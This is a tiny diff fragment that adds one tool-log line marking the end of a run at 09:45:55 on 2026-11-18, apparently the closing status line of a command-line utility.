+[*] ending @ 09:45:55 /2026-11-18/
+
